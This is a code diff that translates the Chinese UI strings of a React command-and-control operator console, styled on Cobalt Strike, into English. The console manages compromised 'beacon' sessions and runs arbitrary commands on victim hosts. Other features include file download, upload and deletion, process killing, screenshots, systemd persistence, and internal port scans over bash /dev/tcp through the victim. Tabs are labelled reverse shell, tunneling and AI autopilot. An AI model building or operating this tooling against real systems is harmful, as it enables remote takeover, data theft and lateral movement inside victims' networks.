@@ -1,10 +1,10 @@
 "use client";
 
-// c2-console.tsx — Cobalt Strike 风格 C2 指挥台（会话功能全量）：
-//   会话表（外部IP/内部IP/主机名/系统/架构/用户/心跳/最后回连/备注）
-//   选中会话 → 功能面板 Tab：Interact（Beacon Console）/ Files（文件浏览器，
-//   原生 download/upload 二进制安全）/ Process（进程+kill）/ Network（内网扫描+netstat）
-//   内置命令：sleep N（原生任务）/ getuid / ps / clear / help；行操作：Note / Remove（下线）
+// c2-console.tsx — Cobalt Strike-style C2 Console (full session features)：
+//   Session table（external IP/internal IP/hostname/OS/architecture/user/heartbeat/last callback/notes）
+//   选中会话 → 功能面板 Tab：Interact（Beacon Console）/ Files（File browser，
+//   原生 download/upload 二进制安全）/ Process（Processes+kill）/ Network（内网扫描+netstat）
+//   Built-in commands:sleep N（原生任务）/ getuid / ps / clear / help；Row actions:Note / Remove（下线）
 import React from "react";
 import { CardContent } from "@/components/ui/card";
 import { Button } from "@/components/ui/button";
@@ -52,7 +52,7 @@ function useTask(beaconId: string) {
     try {
       const r = await api.c2Task(beaconId, type, args);
       const tid = r.data?.task_id;
-      if (!tid) throw new Error("无 taskId");
+      if (!tid) throw new Error("No task ID");
       return await new Promise<{ output: string; error?: string }>((resolve) => {
         const poll = async () => {
           try {
@@ -71,7 +71,7 @@ function useTask(beaconId: string) {
                 return;
               }
             }
-          } catch { /* 轮询抖动 */ }
+          } catch { /* Polling hiccup */ }
         };
         setTimeout(poll, 400);
         pollRef.current = setInterval(poll, 600);
@@ -79,7 +79,7 @@ function useTask(beaconId: string) {
           if (pollRef.current) {
             clearInterval(pollRef.current);
             setBusy(false);
-            resolve({ output: "", error: "超时未回显（beacon 心跳间隔影响）" });
+            resolve({ output: "", error: "Timed out waiting for output (affected by beacon heartbeat interval)" });
           }
         }, timeoutMS);
       });
@@ -131,7 +131,7 @@ export default function C2Console() {
     } catch { /* ignore */ }
   }, []);
 
-  // SSE 实时推送（替代 5s 轮询）+ 10s 兜底刷新
+  // SSE 实时推送（替代 5s 轮询）+ 10s 兜底Refresh
   React.useEffect(() => {
     load();
     const es = new EventSource(`/api/tools/c2/stream`);
@@ -145,16 +145,16 @@ export default function C2Console() {
   const saveCfg = async () => {
     try {
       const r = await api.c2SettingsSet({ url: cfgUrl || undefined, token: cfgToken || undefined });
-      window.alert(r.ok ? "已保存并探活成功" : "已保存，探活失败: " + r.status);
+      window.alert(r.ok ? "Saved and connection check succeeded" : "Saved, but connection check failed: " + r.status);
       setCfgOpen(false);
       setReload((n) => n + 1);
     } catch (e) {
-      window.alert("保存失败: " + (e instanceof Error ? e.message : String(e)));
+      window.alert("Save failed: " + (e instanceof Error ? e.message : String(e)));
     }
   };
 
   const editNote = async (b: BeaconRow) => {
-    const n = window.prompt(`备注 ${b.hostname || b.id}`, b.notes || "");
+    const n = window.prompt(`Note for ${b.hostname || b.id}`, b.notes || "");
     if (n === null) return;
     await fetch(`/api/tools/c2/clients/${encodeURIComponent(b.id)}/notes`, {
       method: "PUT",
@@ -165,7 +165,7 @@ export default function C2Console() {
   };
 
   const removeBeacon = async (b: BeaconRow) => {
-    if (!window.confirm(`下线会话 ${b.hostname}（${b.id.slice(0, 16)}…）？`)) return;
+    if (!window.confirm(`Disconnect session ${b.hostname}（${b.id.slice(0, 16)}…）？`)) return;
     await api.c2Remove(b.id);
     setSel("");
     setReload((x) => x + 1);
@@ -178,20 +178,20 @@ export default function C2Console() {
       <div className="flex flex-wrap items-center gap-2 border-b border-zinc-700 bg-zinc-800 px-3 py-2 text-sm">
         <span className="flex items-center gap-1.5 font-semibold text-red-400"><ZapIcon className="size-4" /> FORANG Strike</span>
         <span className={`rounded px-1.5 text-[10px] ${status?.reachable ? "bg-green-500/20 text-green-400" : "bg-red-500/20 text-red-400"}`}>
-          {status?.reachable ? "teamserver 在线" : "不可达"}
+          {status?.reachable ? "Team server online" : "Unreachable"}
         </span>
         <span className="font-mono text-[13px] text-zinc-400">{status?.url} · token {status?.token_masked}</span>
         <span className="rounded bg-zinc-700 px-1.5 text-[10px]">Beacons {beacons.length}</span>
         <span className="rounded bg-zinc-700 px-1.5 text-[10px]">Listeners {listeners.length}</span>
         <div className="ml-auto flex gap-1">
           <button className="flex items-center gap-1 rounded border border-zinc-600 px-2 py-1 text-[13px] hover:bg-zinc-700" onClick={() => setCfgOpen(!cfgOpen)}>
-            <SettingsIcon className="size-3.5" /> 偏好设置
+            <SettingsIcon className="size-3.5" /> Settings
           </button>
           <button className="flex items-center gap-1 rounded border border-zinc-600 px-2 py-1 text-[13px] hover:bg-zinc-700" onClick={() => setBuilderOpen(!builderOpen)}>
-            <PackageIcon className="size-3.5" /> 生成器
+            <PackageIcon className="size-3.5" /> Builder
           </button>
           <button className="flex items-center gap-1 rounded border border-zinc-600 px-2 py-1 text-[13px] hover:bg-zinc-700" onClick={() => setReload((n) => n + 1)}>
-            <RefreshCw className="size-3.5" /> 刷新
+            <RefreshCw className="size-3.5" /> Refresh
           </button>
         </div>
       </div>
@@ -205,25 +205,25 @@ export default function C2Console() {
       {cfgOpen && (
         <div className="flex flex-wrap items-center gap-2 border-b border-zinc-700 bg-zinc-800/70 px-3 py-2 text-xs">
           <Input className="h-7 w-64 border-zinc-600 bg-zinc-800 font-mono text-[13px] text-zinc-200" placeholder="goc2 admin URL" value={cfgUrl} onChange={(e) => setCfgUrl(e.target.value)} />
-          <Input className="h-7 w-56 border-zinc-600 bg-zinc-800 font-mono text-[13px] text-zinc-200" placeholder="admin token（留空不改）" value={cfgToken} onChange={(e) => setCfgToken(e.target.value)} />
+          <Input className="h-7 w-56 border-zinc-600 bg-zinc-800 font-mono text-[13px] text-zinc-200" placeholder="Admin token (leave blank to keep current)" value={cfgToken} onChange={(e) => setCfgToken(e.target.value)} />
           <Button size="sm" variant="secondary" onClick={saveCfg}>Connect</Button>
-          <span className="text-zinc-500">token 只存服务端</span>
+          <span className="text-zinc-500">Token is stored on the server only</span>
         </div>
       )}
 
-      {/* 会话表 */}
+      {/* Session table */}
       <div className="min-h-0 flex-1 overflow-auto">
         <table className="w-full text-[13px]">
           <thead className="sticky top-0 bg-zinc-800 text-zinc-400">
             <tr className="text-left">
               <th className="px-2 py-1.5">*</th>
-              <th>外部 IP</th><th>内部 IP</th><th>主机名</th><th>操作系统</th><th>架构</th><th>用户</th>
-              <th className="w-16">心跳</th><th className="w-20">最后回连</th><th>备注</th><th className="w-20">操作</th>
+              <th>External IP</th><th>Internal IP</th><th>Hostname</th><th>Operating system</th><th>Architecture</th><th>User</th>
+              <th className="w-16">Heartbeat</th><th className="w-20">Last callback</th><th>Note</th><th className="w-20">Actions</th>
             </tr>
           </thead>
           <tbody>
             {beacons.length === 0 && (
-              <tr><td colSpan={11} className="py-10 text-center text-zinc-500">{status?.reachable ? "无活跃会话——等待 beacon 回连" : "teamserver 不可达（配置 goc2 连接）"}</td></tr>
+              <tr><td colSpan={11} className="py-10 text-center text-zinc-500">{status?.reachable ? "No active sessions — waiting for beacon callback" : "Teamserver unreachable (configure the goc2 connection)"}</td></tr>
             )}
             {beacons.map((b) => (
               <tr key={b.id} className={`cursor-pointer border-b border-zinc-800 hover:bg-zinc-800/60 ${sel === b.id ? "bg-blue-900/30 text-zinc-100" : ""}`} onClick={() => setSel(b.id)}>
@@ -239,8 +239,8 @@ export default function C2Console() {
                 <td className="truncate text-amber-300" title={b.notes}>{b.notes || ""}</td>
                 <td>
                   <span className="flex gap-1.5">
-                    <button title="备注" onClick={(e) => { e.stopPropagation(); editNote(b); }}><PencilIcon className="size-4 text-zinc-500 hover:text-zinc-200" /></button>
-                    <button title="下线会话" onClick={(e) => { e.stopPropagation(); removeBeacon(b); }}><TrashIcon className="size-4 text-zinc-500 hover:text-red-400" /></button>
+                    <button title="Note" onClick={(e) => { e.stopPropagation(); editNote(b); }}><PencilIcon className="size-4 text-zinc-500 hover:text-zinc-200" /></button>
+                    <button title="Disconnect session" onClick={(e) => { e.stopPropagation(); removeBeacon(b); }}><TrashIcon className="size-4 text-zinc-500 hover:text-red-400" /></button>
                   </span>
                 </td>
               </tr>
@@ -256,7 +256,7 @@ export default function C2Console() {
   );
 }
 
-// ---------- 会话功能面板（CS 右键菜单全量） ----------
+// ---------- Session feature panel（CS 右键菜单全量） ----------
 
 function SessionPanel({ beacon, panel, setPanel, onClose, onRefresh }: {
   beacon: BeaconRow;
@@ -266,18 +266,18 @@ function SessionPanel({ beacon, panel, setPanel, onClose, onRefresh }: {
   onRefresh: () => void;
 }) {
   const tabs: { key: Panel; label: string; icon: React.ReactNode }[] = [
-    { key: "interact", label: "交互终端", icon: <TerminalIcon className="size-3.5" /> },
-    { key: "files", label: "文件管理", icon: <FolderIcon className="size-3.5" /> },
-    { key: "process", label: "进程管理", icon: <CpuIcon className="size-3.5" /> },
-    { key: "network", label: "网络探测", icon: <NetworkIcon className="size-3.5" /> },
-    { key: "plugins", label: "后渗透插件", icon: <PuzzleIcon className="size-3.5" /> },
-    { key: "sysinfo", label: "系统信息", icon: <InfoIcon className="size-3.5" /> },
-    { key: "schedule", label: "定时任务", icon: <ClockIcon className="size-3.5" /> },
-    { key: "audit", label: "审计日志", icon: <ScrollTextIcon className="size-3.5" /> },
-    { key: "graph", label: "攻击链路图", icon: <NetworkIcon className="size-3.5" /> },
-    { key: "shell", label: "反弹Shell", icon: <TerminalSquareIcon className="size-3.5" /> },
-    { key: "tunnel", label: "内网穿透", icon: <GlobeIcon className="size-3.5" /> },
-    { key: "autopilot", label: "AI 自动驾驶", icon: <BotIcon className="size-3.5" /> },
+    { key: "interact", label: "Interact", icon: <TerminalIcon className="size-3.5" /> },
+    { key: "files", label: "Files", icon: <FolderIcon className="size-3.5" /> },
+    { key: "process", label: "Processes", icon: <CpuIcon className="size-3.5" /> },
+    { key: "network", label: "Network", icon: <NetworkIcon className="size-3.5" /> },
+    { key: "plugins", label: "Post-exploitation plugins", icon: <PuzzleIcon className="size-3.5" /> },
+    { key: "sysinfo", label: "System Info", icon: <InfoIcon className="size-3.5" /> },
+    { key: "schedule", label: "Scheduled Tasks", icon: <ClockIcon className="size-3.5" /> },
+    { key: "audit", label: "Audit Log", icon: <ScrollTextIcon className="size-3.5" /> },
+    { key: "graph", label: "Attack Graph", icon: <NetworkIcon className="size-3.5" /> },
+    { key: "shell", label: "Reverse Shell", icon: <TerminalSquareIcon className="size-3.5" /> },
+    { key: "tunnel", label: "Network Tunneling", icon: <GlobeIcon className="size-3.5" /> },
+    { key: "autopilot", label: "AI Autopilot", icon: <BotIcon className="size-3.5" /> },
   ];
   return (
     <div className="flex h-72 flex-col border-t border-zinc-700 bg-black">
@@ -323,7 +323,7 @@ function InteractPanel({ beacon, onRefresh }: { beacon: BeaconRow; onRefresh: ()
 
   React.useEffect(() => {
     if (!out.trim()) {
-      setOut(`[*] 会话 ${beacon.hostname}（${beacon.internalIp}）· ${beacon.osType}/${beacon.arch}\n[*] 内置：sleep N 调心跳 | getuid | ps | clear | help；shell/sh 前缀剥离。\n`);
+      setOut(`[*] Session ${beacon.hostname} (${beacon.internalIp}) · ${beacon.osType}/${beacon.arch}\n[*] Built-in: sleep N sets the heartbeat | getuid | ps | clear | help; shell/sh prefixes are stripped.\n`);
     }
   }, [beacon.id]); // eslint-disable-line react-hooks/exhaustive-deps
   React.useEffect(() => { sessionStorage.setItem(`c2_out_${beacon.id}`, out); }, [out, beacon.id]);
@@ -337,12 +337,12 @@ function InteractPanel({ beacon, onRefresh }: { beacon: BeaconRow; onRefresh: ()
     setCmd("");
     if (line === "clear") { setOut(""); return; }
     if (line === "help") {
-      append("[*] 内置：sleep N（调心跳）/ getuid / ps / screenshot（截屏）/ persist [名]（systemd 持久化）/ clear / help。其余命令作为 exec 下发（shell/sh 前缀剥离）。");
+      append("[*] Built-in: sleep N (sets the heartbeat) / getuid / ps / screenshot / persist [name] (systemd persistence) / clear / help. Every other command is dispatched as exec (shell/sh prefixes are stripped).");
       return;
     }
     if (/^sleep\s+\d+(\.\d+)?(\s+\d+(\.\d+)?)?$/i.test(line)) {
       const m = line.match(/^sleep\s+(\d+(?:\.\d+)?)(?:\s+(\d+(?:\.\d+)?))?$/i)!;
-      append(`beacon> ${line}\n[*] 已下发 sleep ${m[1]}s（jitter ${m[2] || 0.1}），下次回连生效。`);
+      append(`beacon> ${line}\n[*] Sent sleep ${m[1]}s（jitter ${m[2] || 0.1}），Takes effect on the next callback.`);
       await run("sleep", { interval: parseFloat(m[1]), jitter: m[2] ? parseFloat(m[2]) : 0.1 });
       onRefresh();
       return;
@@ -351,16 +351,16 @@ function InteractPanel({ beacon, onRefresh }: { beacon: BeaconRow; onRefresh: ()
       append("beacon> screenshot");
       const r = await run("screenshot", {}, 30000);
       if (r.output && r.output.length > 100) {
-        append("[+] 截图成功（base64 PNG，" + r.output.length + " 字符）——已在新窗口打开");
-        try { window.open("data:image/png;base64," + r.output.trim(), "_blank"); } catch { append("[!] 弹窗被拦截，长度：" + r.output.length); }
-      } else append("[!] " + (r.error || "无图像（无头环境）"));
+        append("[+] Screenshot captured (base64 PNG, " + r.output.length + " characters) — opened in a new window");
+        try { window.open("data:image/png;base64," + r.output.trim(), "_blank"); } catch { append("[!] Popup blocked, length: " + r.output.length); }
+      } else append("[!] " + (r.error || "No image (headless environment)"));
       return;
     }
     if (line === "persist" || line.startsWith("persist ")) {
       const name = line.split(" ")[1] || "C2Agent";
       append("beacon> persist " + name);
       const r = await run("persist", { name }, 30000);
-      append(r.output || "[!] " + (r.error || "无输出"));
+      append(r.output || "[!] " + (r.error || "No output"));
       return;
     }
     if (line === "getuid") line = "id";
@@ -370,7 +370,7 @@ function InteractPanel({ beacon, onRefresh }: { beacon: BeaconRow; onRefresh: ()
     hidx.current = -1;
     append(`beacon> ${line}`);
     const r = await exec(line);
-    append(r.output || `[!] ${r.error || "无输出"}`);
+    append(r.output || `[!] ${r.error || "No output"}`);
   };
 
   return (
@@ -380,7 +380,7 @@ function InteractPanel({ beacon, onRefresh }: { beacon: BeaconRow; onRefresh: ()
         <span className="shrink-0 font-mono text-[13px] text-red-400">beacon&gt;</span>
         <input
           className="flex-1 bg-transparent font-mono text-[13px] text-zinc-200 outline-none placeholder:text-zinc-600"
-          placeholder={busy ? "…" : "shell whoami / sleep 5（Enter，↑↓ 历史）"}
+          placeholder={busy ? "…" : "shell whoami / sleep 5 (Enter, ↑↓ for history)"}
           value={cmd}
           disabled={busy}
           onChange={(e) => setCmd(e.target.value)}
@@ -407,7 +407,7 @@ function InteractPanel({ beacon, onRefresh }: { beacon: BeaconRow; onRefresh: ()
   );
 }
 
-// ---------- Files（CS 文件浏览器：原生 download/upload） ----------
+// ---------- Files（CS File browser：原生 download/upload） ----------
 
 interface FileEntry { perms: string; size: string; date: string; name: string; isDir: boolean }
 
@@ -468,7 +468,7 @@ function FilesPanel({ beacon }: { beacon: BeaconRow }) {
     const dest = p ?? cwd;
     setMsg("");
     const r = await exec(isWin ? `dir /A "${dest}"` : `ls -la ${JSON.stringify(dest)}`);
-    if (!r.output) { setMsg("[!] " + (r.error || "无输出")); setEntries([]); setRaw(r.output); return; }
+    if (!r.output) { setMsg("[!] " + (r.error || "No output")); setEntries([]); setRaw(r.output); return; }
     setRaw(r.output);
     const es = isWin ? parseDirWin(r.output) : parseLs(r.output);
     es.sort((a, b) => (b.isDir ? 1 : 0) - (a.isDir ? 1 : 0) || a.name.localeCompare(b.name));
@@ -480,10 +480,10 @@ function FilesPanel({ beacon }: { beacon: BeaconRow }) {
   React.useEffect(() => { ls(cwd); }, [beacon.id]); // eslint-disable-line react-hooks/exhaustive-deps
 
   const download = async (f: FileEntry) => {
-    if (f.isDir) return void setMsg("[!] 目录不支持直接下载（exec tar 打包后下载）");
-    setMsg("[*] 下载中…");
+    if (f.isDir) return void setMsg("[!] Directories cannot be downloaded directly (use exec tar to archive first)");
+    setMsg("[*] Downloading…");
     const r = await run("download", { path: jpath(f.name) }, 30000);
-    if (!r.output) return setMsg("[!] " + (r.error || "下载失败"));
+    if (!r.output) return setMsg("[!] " + (r.error || "Download failed"));
     try {
       const bin = atob(r.output.trim());
       const bytes = new Uint8Array(bin.length);
@@ -492,9 +492,9 @@ function FilesPanel({ beacon }: { beacon: BeaconRow }) {
       a.href = URL.createObjectURL(new Blob([bytes]));
       a.download = f.name;
       a.click();
-      setMsg(`[*] 已下载 ${f.name}（${bytes.length} 字节）`);
+      setMsg(`[*] Downloaded ${f.name} (${bytes.length} bytes)`);
     } catch {
-      setMsg("[!] 内容解码失败：" + r.output.slice(0, 60));
+      setMsg("[!] Failed to decode content:" + r.output.slice(0, 60));
     }
   };
 
@@ -509,27 +509,27 @@ function FilesPanel({ beacon }: { beacon: BeaconRow }) {
         fr.onload = () => res(String(fr.result).split(",")[1] || "");
         fr.readAsDataURL(f);
       });
-      setMsg("[*] 上传中…");
+      setMsg("[*] Uploading…");
       const r = await run("upload", { path: jpath(f.name), data: b64 }, 60000);
-      setMsg(!r.error ? `[*] 已上传 ${f.name}` : `[!] 上传：${r.error}`);
+      setMsg(!r.error ? `[*] Uploaded ${f.name}` : `[!] Upload: ${r.error}`);
       ls(cwd);
     };
     inp.click();
   };
 
   const del = async (f: FileEntry) => {
-    if (!window.confirm(`删除 ${f.name}？`)) return;
+    if (!window.confirm(`Delete ${f.name}?`)) return;
     const jp = jpath(f.name);
     const rmCmd = isWin
       ? (f.isDir ? `rmdir /S /Q "${jp}"` : `del /F /Q "${jp}"`)
       : `rm -rf ${JSON.stringify(jp)}`;
     const r = await exec(rmCmd);
-    setMsg(r.output || r.error || "[*] 已删除");
+    setMsg(r.output || r.error || "[*] Deleted");
     ls(cwd);
   };
 
   const mkdir = async () => {
-    const n = window.prompt("新目录名");
+    const n = window.prompt("New directory name");
     if (!n) return;
     await exec(isWin ? `md "${jpath(n)}"` : `mkdir -p ${JSON.stringify(jpath(n))}`);
     ls(cwd);
@@ -544,11 +544,11 @@ function FilesPanel({ beacon }: { beacon: BeaconRow }) {
   return (
     <div className="flex h-full flex-col text-[13px]">
       <div className="flex flex-wrap items-center gap-1 border-b border-zinc-800 px-2 py-1">
-        <button className="flex items-center gap-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700 disabled:opacity-40" onClick={() => ls(cwd)} disabled={busy}><RefreshCw className={`size-4 ${busy ? "animate-spin" : ""}`} /> 刷新</button>
-        <button className="flex items-center gap-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700" onClick={upload}><FolderUpIcon className="size-3" /> 上传</button>
-        <button className="flex items-center gap-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700 disabled:opacity-40" disabled={!selName} onClick={() => selRef.current && download(selRef.current)}><FolderDownIcon className="size-3" /> 下载</button>
-        <button className="flex items-center gap-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700" onClick={mkdir}><FolderPlusIcon className="size-3" /> 新目录</button>
-        <button className="flex items-center gap-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700 disabled:opacity-40" disabled={!selName} onClick={() => selRef.current && del(selRef.current)}><TrashIcon className="size-3" /> 删除</button>
+        <button className="flex items-center gap-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700 disabled:opacity-40" onClick={() => ls(cwd)} disabled={busy}><RefreshCw className={`size-4 ${busy ? "animate-spin" : ""}`} /> Refresh</button>
+        <button className="flex items-center gap-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700" onClick={upload}><FolderUpIcon className="size-3" /> Upload</button>
+        <button className="flex items-center gap-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700 disabled:opacity-40" disabled={!selName} onClick={() => selRef.current && download(selRef.current)}><FolderDownIcon className="size-3" /> Download</button>
+        <button className="flex items-center gap-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700" onClick={mkdir}><FolderPlusIcon className="size-3" /> New folder</button>
+        <button className="flex items-center gap-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700 disabled:opacity-40" disabled={!selName} onClick={() => selRef.current && del(selRef.current)}><TrashIcon className="size-3" /> Delete</button>
         <span className="mx-1 h-3 w-px bg-zinc-700" />
         <input
           className="min-w-0 flex-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 font-mono text-zinc-200 outline-none focus:border-blue-500"
@@ -558,9 +558,9 @@ function FilesPanel({ beacon }: { beacon: BeaconRow }) {
       </div>
       <div className="min-h-0 flex-1 overflow-auto">
         <table className="w-full">
-          <thead className="sticky top-0 bg-zinc-900 text-zinc-500"><tr className="text-left"><th className="px-2 py-1">名称</th><th className="w-28">大小</th><th className="w-40">修改时间</th><th className="w-24">权限</th></tr></thead>
+          <thead className="sticky top-0 bg-zinc-900 text-zinc-500"><tr className="text-left"><th className="px-2 py-1">Name</th><th className="w-28">Size</th><th className="w-40">Modified</th><th className="w-24">Permissions</th></tr></thead>
           <tbody>
-            {entries.length === 0 && <tr><td colSpan={4} className="py-4 text-center text-zinc-500">{busy ? "加载…" : "空（输入路径回车浏览）"}</td></tr>}
+            {entries.length === 0 && <tr><td colSpan={4} className="py-4 text-center text-zinc-500">{busy ? "Loading…" : "Empty (enter a path and press Enter to browse)"}</td></tr>}
             {entries.map((f) => (
               <tr key={f.name}
                 className={`cursor-pointer border-b border-zinc-800/60 hover:bg-zinc-800/60 ${selName === f.name ? "bg-blue-900/30" : ""}`}
@@ -582,7 +582,7 @@ function FilesPanel({ beacon }: { beacon: BeaconRow }) {
   );
 }
 
-// ---------- Process（进程 + kill） ----------
+// ---------- Process（Processes + kill） ----------
 
 function ProcessPanel({ beacon }: { beacon: BeaconRow }) {
   const [raw, setRaw] = React.useState("");
@@ -620,15 +620,15 @@ function ProcessPanel({ beacon }: { beacon: BeaconRow }) {
     <div className="flex h-full flex-col text-[13px]">
       <div className="flex items-center gap-2 border-b border-zinc-800 px-2 py-1">
         <button className="flex items-center gap-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700 disabled:opacity-40" onClick={list} disabled={busy}>
-          <RefreshCw className={`size-4 ${busy ? "animate-spin" : ""}`} /> {isWin ? "tasklist" : "ps aux（前 80）"}
+          <RefreshCw className={`size-4 ${busy ? "animate-spin" : ""}`} /> {isWin ? "tasklist" : "ps aux (first 80)"}
         </button>
-        <span className="text-zinc-500">行内 Kill 对目标进程发 {isWin ? "taskkill /F" : "kill -9"}</span>
+        <span className="text-zinc-500">Inline Kill sends {isWin ? "taskkill /F" : "kill -9"} to the target process</span>
       </div>
       <div className="min-h-0 flex-1 overflow-auto">
         <table className="w-full">
-          <thead className="sticky top-0 bg-zinc-900 text-zinc-500"><tr className="text-left"><th className="w-16 px-2 py-1">PID</th><th>命令</th><th className="w-14" /></tr></thead>
+          <thead className="sticky top-0 bg-zinc-900 text-zinc-500"><tr className="text-left"><th className="w-16 px-2 py-1">PID</th><th>Command</th><th className="w-14" /></tr></thead>
           <tbody>
-            {rows.length === 0 && <tr><td colSpan={3} className="py-4 text-center text-zinc-500">{busy ? "加载…" : "（刷新获取）"}</td></tr>}
+            {rows.length === 0 && <tr><td colSpan={3} className="py-4 text-center text-zinc-500">{busy ? "Loading…" : "(refresh to load)"}</td></tr>}
             {rows.map((p) => (
               <tr key={p.pid} className="border-b border-zinc-800/60 hover:bg-zinc-800/60">
                 <td className="px-2 py-0.5 font-mono text-zinc-300">{p.pid}</td>
@@ -644,7 +644,7 @@ function ProcessPanel({ beacon }: { beacon: BeaconRow }) {
   );
 }
 
-// ---------- Network（内网扫描 + netstat） ----------
+// ---------- Network（Internal network scan + netstat） ----------
 
 function NetworkPanel({ beacon }: { beacon: BeaconRow }) {
   const [host, setHost] = React.useState("127.0.0.1");
@@ -656,7 +656,7 @@ function NetworkPanel({ beacon }: { beacon: BeaconRow }) {
   // 以目标机为跳板探测：Linux=bash /dev/tcp 并发；Windows=PowerShell TcpClient
   const scan = async () => {
     const ps = ports.split(",").map((x) => x.trim()).filter(Boolean);
-    setOut("[*] 扫描中…");
+    setOut("[*] Scanning…");
     let r: { output: string; error?: string };
     if (isWin) {
       // PS 脚本走 -EncodedCommand（base64 UTF-16LE）——-Command "...$var..." 经
@@ -673,13 +673,13 @@ function NetworkPanel({ beacon }: { beacon: BeaconRow }) {
       const p = ps.join(" ");
       r = await exec(`bash -c 'for p in ${p}; do (echo >/dev/tcp/${host}/$p) 2>/dev/null && echo "OPEN ${host}:$p"; done; echo SCAN-DONE'`);
     }
-    setOut(r.output || "[!] " + (r.error || "无输出"));
+    setOut(r.output || "[!] " + (r.error || "No output"));
   };
 
   const netstat = async () => {
-    setOut("[*] 获取中…");
+    setOut("[*] Loading…");
     const r = await exec(isWin ? "netstat -ano" : "netstat -antp 2>/dev/null | head -60 || netstat -an | head -60");
-    setOut(r.output || "[!] " + (r.error || "无输出"));
+    setOut(r.output || "[!] " + (r.error || "No output"));
   };
 
   return (
@@ -689,9 +689,9 @@ function NetworkPanel({ beacon }: { beacon: BeaconRow }) {
         <input className="w-56 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 font-mono text-zinc-200 outline-none" value={ports} onChange={(e) => setPorts(e.target.value)} placeholder="ports" />
         <button className="rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700 disabled:opacity-40" onClick={scan} disabled={busy}>Portscan</button>
         <button className="rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700 disabled:opacity-40" onClick={netstat} disabled={busy}>netstat</button>
-        <span className="text-zinc-500">以目标机为跳板探测内网（授权测试）</span>
+        <span className="text-zinc-500">Probe the internal network through the target host (authorized testing)</span>
       </div>
-      <pre className="min-h-0 flex-1 overflow-auto whitespace-pre-wrap px-2 py-1 font-mono text-zinc-300">{out || "（结果）"}</pre>
+      <pre className="min-h-0 flex-1 overflow-auto whitespace-pre-wrap px-2 py-1 font-mono text-zinc-300">{out || "(results)"}</pre>
     </div>
   );
 }
